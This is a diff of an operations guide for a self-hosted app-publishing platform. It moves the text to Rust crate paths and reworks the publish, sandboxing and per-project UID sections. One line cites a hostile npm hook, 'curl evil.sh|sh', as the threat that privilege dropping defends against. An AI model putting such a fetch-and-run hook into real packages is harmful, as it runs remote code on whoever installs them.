@@ -125,30 +125,20 @@ shows the API logs).
 
 ---
 
-## 5. Step 4 — Verify the publish pipeline (Wave 22)
+## 5. Step 4 — Verify the publish pipeline
 
-A Linux-only end-to-end harness exercises the full publish path —
-`DoableCloudAdapter.deploy()`, `nodeStandaloneAdapter.start()`, the
-per-app systemd unit, the Caddy admin route insertion, and the
-upstream HTTP probe — for both a Node-process framework (Phase A) and
-a static-SPA framework (Phase B):
+The tests of the API publish a static project and one with a server of its
+own, then look at both sites. They need a Postgres where they may make
+databases:
 
 ```bash
-cd /root/doable/services/api
-set -a; source ../../.env; set +a
-./node_modules/.bin/tsx scripts/verify-e2e-publish.ts
+TEST_DATABASE_URL=postgres://user@127.0.0.1:5432/postgres \
+  cargo test -p rigo-api --test own published
 ```
 
-Expected output: 12 `[PASS]` lines (Phase A: 7 steps —
-materialise → deploy → start → systemd active → HTTP probe → cgroup
-metrics → stop; Phase B: 5 steps — materialise vite-react fixture →
-deploy static → Caddy file_server route inserted → HTTPS probe via
-loopback Host header → teardown), followed by a final
-`ALL STEPS PASS` line. Any FAIL line aborts with a non-zero exit
-code; capture the full output before opening an incident.
-
-The harness uses ports `39000–39999` (Wave 21 reserved range) so it
-will not collide with the production allocator's `30000–38999` range.
+They start servers without systemd. To check the unit and the Caddy route
+of this machine, publish a project (step 5) and run
+`systemctl status 'doable-app@*.service'`.
 
 ---
 
@@ -157,17 +147,15 @@ will not collide with the production allocator's `30000–38999` range.
 From the dashboard:
 
 1. Click **+ New project**.
-2. Pick a framework from the eight first-class options (Vite-React,
-   Next.js, Nuxt, SvelteKit, Astro, Hono, FastAPI, Django) — or type
-   a prompt and let the heuristic detector pick.
+2. Pick a framework (Vite-React, or Next.js when an admin has enabled
+   it), or type a prompt.
 3. Wait for the editor to open (scaffold runs in the background; the
    `RuntimePanel` overlay appears in the bottom-right of the preview
    iframe once `scaffoldStatus === "ready"`).
 4. Iterate, then click **Publish** in the editor toolbar.
-5. The pipeline routes to the correct adapter — `static-spa` for
-   pure-static builds, `node-standalone` for SSR/SSG Node frameworks,
-   `python-asgi` for FastAPI / Django — and assigns the project a
-   `*.${DOMAIN}` subdomain.
+5. A static build is copied to the sites folder; Next.js and TanStack
+   Start get a server of their own. The project gets a `*.${DOMAIN}`
+   subdomain.
 6. The published URL appears in the toast and in the **Runtime** page
    (workspace nav → Runtime).
 
@@ -184,21 +172,17 @@ so these ports are reachable only via the Cloudflare Tunnel after
 Caddy + the per-host route route the request — they are never
 internet-reachable directly.
 
-**Static-SPA pipeline.** Pure-static framework builds (Vite-React
-default, Astro non-SSR, etc.) are staged to
+**Static-SPA pipeline.** Pure-static builds (Vite-React, Next.js with `output: "export"`) are staged to
 `/data/sites/{slug}/{env}/` and served by Caddy with `file_server`,
 no per-project process. Caddy's admin API inserts the route at
 publish time.
 
-**Process-kind pipeline.** Node and Python frameworks stage build
-output to `dist-server/` inside the project tree. The
-`doable-app@.service` systemd template unit reads the project's
-`ExecStart` from a per-project drop-in
-(`/etc/systemd/system/doable-app@<slug>.service.d/override.conf`)
-that the runtime adapter writes. `node-standalone` picks the first
-existing of `dist-server/server.js → index.mjs → index.js →
-entry.mjs`. `python-asgi` dispatches `uvicorn` (FastAPI / Django ASGI)
-or `gunicorn` (Django WSGI) by inspecting `dist-server/` contents.
+**Process-kind pipeline.** Projects with a server have their build in
+`dist-server/` inside the project tree. The `doable-app@.service`
+systemd template unit reads the project's `ExecStart`
+(`node dist-server/server.js`) from a drop-in
+(`/etc/systemd/system/doable-app@<address>.service.d/override.conf`)
+that `rigo-api` writes.
 
 **Sandboxing.** `dovault` enforces per-project cgroup limits (CPU,
 memory) and `IPAddressDeny` so a runaway or hostile project process
@@ -216,7 +200,7 @@ Windows/macOS dev returns `source: "none"` with null fields.
 
 **Build-time isolation.** Every `next build` / `vite build` /
 `pip install` / `npm install` driven by
-`services/api/src/deploy/builder.ts` now runs inside a `dovault`
+`crates/rigo-api/src/deploy/build.rs` now runs inside a `dovault`
 jail with a cgroup memory cap of 1 GB, CPU 100 %, max 512 processes,
 and a filesystem sandbox limited to the project directory. Network
 egress is allowed during build for the public registries (npm,
@@ -225,14 +209,14 @@ only is the next hardening pass.
 
 **Runtime isolation.** Production apps run under systemd with
 defense-in-depth across UID, namespace, kernel, and syscall layers.
-The `node-standalone` and `python-asgi` adapters write hardening
+`crates/rigo-api/src/deploy/server.rs` writes hardening
 directives into the per-project drop-in covering the following
 categories:
 
-- **Per-project UID, no shared user.** `DynamicUser=yes` — systemd
-  auto-allocates a unique transient UID for each
-  `doable-app@<slug>.service` instance, replacing the shared
-  `doable-app` user from Wave 25. A kernel break on one app cannot
+- **Per-project UID, no shared user.** Each
+  `doable-app@<address>.service` instance runs as the user of its
+  project (a number from 10001 to 65000), the same as its build and
+  its preview. A kernel break on one app cannot
   reach another via UID overlap. `PrivateUsers=yes` adds a user
   namespace mapping so apps see their own UID/GID universe rather
   than the host's.
@@ -391,13 +375,13 @@ Linux UID drawn from a single 55,000-slot pool (UIDs 10001..65000):
   doesn't require a passwd entry for `setpriv --reuid` or `chown`.
   Auto-scaling without ops intervention.
 - The API allocates a UID per project on dev start AND on build start
-  (`services/api/src/runtime/dev-uid-allocator.ts`). Allocation is
+  (`crates/rigo-api/src/preview/owners.rs`). Allocation is
   idempotent per `projectId` — dev and build for the same project
   share the same UID, so chown doesn't fight ownership.
 - **Dev preview spawn** (`crates/rigo-api/src/preview/start.rs`)
   wraps with `setpriv --reuid <uid> --regid <uid> --clear-groups --`
   so the dev process drops privileges before exec.
-- **Build/publish spawn** (`services/api/src/deploy/builder.ts`)
+- **Build/publish spawn** (`crates/rigo-api/src/deploy/build.rs`)
   applies the **same** setpriv wrap. Closes the
   malicious-postinstall-as-root vector — a hostile
   `"postinstall": "curl evil.sh|sh"` in a user's `package.json` runs
@@ -499,9 +483,9 @@ kernel-exploit escalation. May break weird debugger workflows
   auto-start). Cloudflare: `journalctl -u cloudflared -f`. Caddy:
   `journalctl -u caddy -f`.
 - **Per-published-app logs.** Each published project has a unit
-  named `doable-app@<slug>.service` — tail with
-  `journalctl -u 'doable-app@<slug>.service' -f`. Status:
-  `systemctl status 'doable-app@<slug>.service'`.
+  named `doable-app@<address>.service` — tail with
+  `journalctl -u 'doable-app@<address>.service' -f`. Status:
+  `systemctl status 'doable-app@<address>.service'`.
 - **Caddy admin API.** Live config dump:
   `curl http://127.0.0.1:2019/config/ | jq` — useful when a
   `*.${DOMAIN}` host is not routing.
@@ -527,7 +511,7 @@ kernel-exploit escalation. May break weird debugger workflows
   unit restarts the tmux session, which respawns `tsx watch` on
   api + ws and `next start` on web. Per-app units
   (`doable-app@*.service`) are not touched by this restart — bounce
-  them individually with `systemctl restart 'doable-app@<slug>.service'`
+  them individually with `systemctl restart 'doable-app@<address>.service'`
   if needed.
 - **Swap.** The installer creates a 2 GB swapfile at `/swapfile`
   when total RAM is below 4 GB (otherwise 1 GB). Adjust by editing
@@ -622,7 +606,7 @@ Three of the security primitives in the bare-metal install need
 `CAP_SYS_ADMIN` and live cgroup delegation:
 
 - **systemd as PID 1** — runs the per-project
-  `doable-app@<slug>.service` units that carry the Wave 25-27
+  `doable-app@<address>.service` units that carry the Wave 25-27
   hardening directives.
 - **bubblewrap user namespaces** — `dovault.spawn` uses
   `CLONE_NEWUSER` to put each build / dev-server / runtime in its own
